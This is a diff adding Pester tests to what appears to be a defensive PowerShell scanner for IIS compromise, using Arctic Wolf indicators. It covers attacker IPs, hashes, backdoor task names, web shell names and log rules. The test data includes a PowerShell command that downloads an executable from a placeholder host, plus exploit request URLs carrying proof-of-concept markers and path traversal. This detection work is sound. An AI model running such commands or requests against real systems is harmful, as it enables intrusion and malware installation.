@@ -315,11 +315,11 @@ Describe 'Log and command patterns added in 1.1.0' {
 
 Describe 'Field Effect update 8 checks' {
     BeforeAll {
-        $m = [regex]::Match($Source, "'VB conditional compile in the URL \(single vendor\)'\s*=\s*@\{ Sev = '(?<sev>\w+)'; Rx = '(?<rx>[^']+)' \}")
+        $m = [regex]::Match($Source, "'VB conditional compile in the URL'\s*=\s*@\{ Sev = '(?<sev>\w+)'; Rx = '(?<rx>[^']+)' \}")
         $script:CondSev = $m.Groups['sev'].Value
         $script:CondRx = $m.Groups['rx'].Value
     }
-    It 'reports the conditional-compile log pattern as Medium (one vendor)' {
+    It 'reports the conditional-compile log pattern as Medium' {
         $CondSev | Should -Be 'Medium'
     }
     It 'flags <Line>' -ForEach @(
@@ -331,7 +331,7 @@ Describe 'Field Effect update 8 checks' {
     }
     It 'does not flag an ordinary request' {
         'GET /index.aspx?If=P 200' | Should -Not -Match $CondRx
-        'GET /a/#If+P=2 200' | Should -Not -Match $CondRx
+        'GET /docs/%23Constants.aspx 200' | Should -Not -Match $CondRx
     }
     It 'checks for the default_jsbg.ashx path in the web root' {
         $Source | Should -Match 'inetpub\\wwwroot\\default_jsbg\.ashx'
@@ -2092,6 +2092,155 @@ Describe '2.3.0 vendor batch: Elastic, Lupovis, Acronis TRU, Cynet, Kaseya' {
         }
         It 'rates an indicator command High whatever started it' {
             Get-WebChildSeverity 'C:\ProgramData\MSAgent\pl\npp_ab12c\notepad++.exe' 'notepad++.exe C:\Windows\Temp\nemesis_collect.ps1' | Should -Be 'High'
+        }
+    }
+}
+
+Describe '2.3.1 Arctic Wolf indicators and log-rule fixes' {
+    Context 'Arctic Wolf first-hand network indicators and hashes' {
+        It 'lists the exploitation sources and the stage 1 host' {
+            foreach ($ip in '211.167.38.218', '211.167.38.226', '130.94.37.220') { $IocIPs | Should -Contain $ip }
+        }
+        It 'leaves out an IP without a role, shared Cloudflare addresses and abused public services' {
+            foreach ($ip in '186.190.215.154', '172.64.80.1', '172.67.170.157') { $IocIPs | Should -Not -Contain $ip }
+            foreach ($d in 'webhook.site', 'ntfy.sh') { $IocDomains | Should -Not -Contain $d }
+        }
+        It 'lists the TdAgent loader, backdoor and marker-file hashes' {
+            foreach ($h in '241e5259ce7f12e1b92d8cd6c60496ddd027bbb089955830415a561a1bb1119f', '358484b3cd2d1c737197a8ece8b174d0c4a981154a95dc81aaead02e50c0a5c3',
+                'a7ec1c094397b6c44e12d282254efd2c9e887cc3152a6ff22fd26c252db9b98c', '405b5839743f27d94390017b9c049eb370338f44cf4dc170a717a2d7d5aaa306',
+                '9546cd1caad69b97165ff260f7b779deb39a2834f73bf689e197c4a5b9a2ba85') {
+                $IocHashes.ContainsKey($h) | Should -BeTrue
+            }
+        }
+        It 'credits Arctic Wolf in the catalogue' {
+            $cat = Get-Content -Raw (Join-Path $PSScriptRoot '..\data\indicators.json') | ConvertFrom-Json
+            foreach ($v in '211.167.38.218', '130.94.37.220', '241e5259ce7f12e1b92d8cd6c60496ddd027bbb089955830415a561a1bb1119f', 'WinNetCacheSvc', 'X-VulTriggered') {
+                @($cat | Where-Object value -eq $v | Where-Object source_name -eq 'Arctic Wolf').Count | Should -Be 1
+            }
+        }
+    }
+
+    Context 'TdAgent backdoor on the host' {
+        It 'rates the TdAgent task <Name> High' -ForEach @(@{ Name = 'WinNetCacheSvc' }, @{ Name = 'WinNetCacheSvcBoot' }) {
+            Get-IocTaskSeverity $Name | Should -Be 'High'
+        }
+        It 'does not rate a similar task name' {
+            Get-IocTaskSeverity 'WinNetCache' | Should -BeNullOrEmpty
+        }
+        It 'knows the TdAgent Run value' {
+            $RunKeyIocNames | Should -Contain 'WinNetCacheSvc'
+        }
+        It 'knows the TdAgent files in Temp: <Name> is <Hit>' -ForEach @(
+            @{ Name = 'nwt.exe'; Hit = $true }; @{ Name = 'tdup_trace.log'; Hit = $true }
+            @{ Name = '.X83d322-u'; Hit = $true }; @{ Name = '.X19841f-u'; Hit = $true }
+            @{ Name = 'nwt.exe.bak'; Hit = $false }; @{ Name = '.Xzz-u'; Hit = $false }
+        ) {
+            $Name -match $TempNameRegex | Should -Be $Hit
+        }
+        It 'finds the loader in <Text>' -ForEach @(
+            @{ Text = 'powershell -c iwr http://x/nw2.exe -OutFile $env:TEMP\a.exe' }
+            @{ Text = 'C:\ProgramData\nwt.exe --bypass' }
+            @{ Text = 'powershell -File C:\Users\Public\7d7f94ffc8.ps1' }
+        ) {
+            Test-CmdIoc $Text | Should -BeTrue
+        }
+        It 'recognises a ransomware extension: <Name> is <Hit>' -ForEach @(
+            @{ Name = 'orders.mdf.sorry'; Hit = $true }; @{ Name = 'report.docx.tmpab'; Hit = $true }
+            @{ Name = 'orders.mdf.wxx'; Hit = $true }; @{ Name = 'sorry.txt'; Hit = $false }; @{ Name = 'x.tmpabc'; Hit = $false }
+        ) {
+            $Name -match $RansomExtRx | Should -Be $Hit
+        }
+    }
+
+    Context 'web shells, probe paths and exploit headers' {
+        It 'rates the written web shells by exact name: <Name> is <Hit>' -ForEach @(
+            @{ Name = 'resp1a2b3.aspx'; Hit = $true }; @{ Name = 'nms_k7p.aspx'; Hit = $true }
+            @{ Name = 'resp1a2b4.aspx'; Hit = $false }; @{ Name = 'ant.aspx'; Hit = $false }
+        ) {
+            $Name -match $WebShellNameRx | Should -Be $Hit
+        }
+        It 'reports requests for the written web shells High' {
+            '2026-12-09 10:00:00 10.0.0.5 GET /uploads/nms_k7p.aspx - 443 - 1.2.3.4 - 200' | Should -Match $LogPatterns['Web shell request'].Rx
+        }
+        It 'treats ant.aspx (reported, one vendor) as Medium: <Text> is <Hit>' -ForEach @(
+            @{ Text = '2026-12-09 10:00:00 10.0.0.5 POST /ant.aspx - 80 - 1.2.3.4 - 200'; Hit = $true }
+            @{ Text = '2026-12-09 10:00:00 10.0.0.5 GET /plant.aspx - 80 - 1.2.3.4 - 200'; Hit = $false }
+            @{ Text = '2026-12-09 10:00:00 10.0.0.5 GET /antenna.aspx - 80 - 1.2.3.4 - 200'; Hit = $false }
+        ) {
+            $p = $LogPatterns['AntSword shell request ant.aspx (single vendor)']
+            $p.Sev | Should -Be 'Medium'
+            $Text -match $p.Rx | Should -Be $Hit
+            'ant.aspx' | Should -Match $ReportedShellNameRx
+            'plant.aspx' | Should -Not -Match $ReportedShellNameRx
+        }
+        It 'reports the exploit probe path <Path>' -ForEach @(
+            @{ Path = '/nemesiis-probe.aspx' }; @{ Path = '/NonexistantProbe.aspx.js' }; @{ Path = '/Probe.ashx' }; @{ Path = '/iisstart.htm.js' }
+        ) {
+            $p = $LogPatterns['Exploit probe path (Arctic Wolf)']
+            $p.Sev | Should -Be 'Medium'
+            "2026-12-09 10:00:00 10.0.0.5 GET $Path - 80 - 1.2.3.4 - 404" | Should -Match $p.Rx
+        }
+        It 'leaves the normal IIS start page alone' {
+            '2026-12-09 10:00:00 10.0.0.5 GET /iisstart.htm - 80 - 1.2.3.4 - 200' | Should -Not -Match $LogPatterns['Exploit probe path (Arctic Wolf)'].Rx
+        }
+        It 'reports the public PoC markers in a URL: <Text>' -ForEach @(
+            @{ Text = '2026-12-09 10:00:00 10.0.0.5 GET /x/r.Headers(%22X-VulTriggered%22)=%22True%22/default.aspx - 80 - 1.2.3.4 - 500' }
+            @{ Text = '2026-12-09 10:00:00 10.0.0.5 GET /x/AddHeader(%22X-Marker%22,%22hackedhacked%22)/default.aspx - 80 - 1.2.3.4 - 500' }
+        ) {
+            $p = $LogPatterns['Public PoC marker in the URL']
+            $p.Sev | Should -Be 'High'
+            $Text | Should -Match $p.Rx
+            $Text | Should -Match $ExploitRx
+        }
+        It 'reads the Arctic Wolf exploit headers when the site logs them' {
+            foreach ($h in 'sc(x-vultriggered)', 'x-proof', 'sc(x-proof)', 'x-whoami', 'sc(x-whoami)', 'x-out', 'sc(x-out)') { $ImplantHeaderFields | Should -Contain $h }
+        }
+        It 'leaves out X-Rid, a request-id name applications use' {
+            $ImplantHeaderFields | Should -Not -Contain 'x-rid'
+        }
+    }
+
+    Context 'log rules from a community query, checked against Arctic Wolf' {
+        It 'finds VB source in the URL: <Text>' -ForEach @(
+            @{ Text = 'GET /x/HttpContext.Current.Request.Headers/a.aspx - 80' }
+            @{ Text = 'GET /x/R(__ctrl)/a.aspx - 80' }
+        ) {
+            $Text | Should -Match $LogPatterns['VB source in the URL'].Rx
+        }
+        It 'finds any VB directive in the URL: <Text> is <Hit>' -ForEach @(
+            @{ Text = 'GET /a/%23If%20X=1/b 200'; Hit = $true }
+            @{ Text = 'GET /a/%23End%20If/b 200'; Hit = $true }
+            @{ Text = 'GET /a/#EndIf/b 200'; Hit = $true }
+            @{ Text = 'GET /a/%23ExternalSource(%22x%22,1)/b 200'; Hit = $true }
+            @{ Text = 'GET /a/#Const+P=1/b 200'; Hit = $true }
+            @{ Text = 'GET /a/%23Iframe/b 200'; Hit = $false }
+            @{ Text = 'GET /search.aspx q=%23Ifs 200'; Hit = $false }
+        ) {
+            $p = $LogPatterns['VB conditional compile in the URL']
+            $p.Sev | Should -Be 'Medium'
+            $Text -match $p.Rx | Should -Be $Hit
+        }
+        It 'reads a VB type suffix in the /:..,1) prefix: <Line>' -ForEach @(
+            @{ Line = '2026-12-12 10:00:00 10.0.0.5 GET /:?,1S)/x - 443' }
+            @{ Line = '2026-12-12 10:00:00 10.0.0.5 GET /:?,12L)/x - 443' }
+            @{ Line = '2026-12-12 10:00:00 10.0.0.5 GET /:?,1US)/x - 443' }
+        ) {
+            $Line | Should -Match $QuoteRx
+        }
+        It 'reports a WinSxS or aspnet_webadmin path: <Text>' -ForEach @(
+            @{ Text = 'GET /x/Windows/WinSxS/amd64_aspnet_webadmin_b03f/logon.aspx - 80' }
+            @{ Text = 'GET /..%5cWindows%5cWinSxS%5cx%5chandler.ashx - 80' }
+            @{ Text = 'GET /WinSxS/x/default.aspx - 80' }
+        ) {
+            $p = $LogPatterns['WinSxS or aspnet_webadmin path (public PoC)']
+            $p.Sev | Should -Be 'High'
+            $Text | Should -Match $p.Rx
+            $Text | Should -Match $ExploitRx
+        }
+        It 'reports three dots before a backslash: <Text>' -ForEach @(
+            @{ Text = 'GET /...\x.aspx - 80' }; @{ Text = 'GET /...%5cx.aspx - 80' }
+        ) {
+            $Text | Should -Match $LogPatterns['"..." path segment (3+ dots)'].Rx
         }
     }
 }
